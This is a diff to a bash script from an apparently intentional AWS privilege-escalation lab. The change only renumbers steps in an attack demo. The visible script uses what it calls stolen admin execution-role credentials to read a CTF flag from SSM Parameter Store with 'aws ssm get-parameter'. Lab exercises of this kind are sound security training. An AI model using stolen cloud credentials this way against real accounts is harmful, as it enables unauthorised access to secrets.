@@ -428,14 +428,12 @@ else
 fi
 echo ""
 
-# [EXPLOIT] Step 11: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 11: Escalation proven by CTF flag capture below${NC}"
 echo ""
 
-# [EXPLOIT] Step 12: Capture the CTF flag
+# [EXPLOIT] Step 11: Capture the CTF flag
 # The stolen execution role credentials carry full admin permissions, which include
 # ssm:GetParameter. We read the flag directly using those credentials.
-echo -e "${YELLOW}Step 12: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/bedrock-004-to-admin"
 
 show_attack_cmd "Attacker (stolen role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
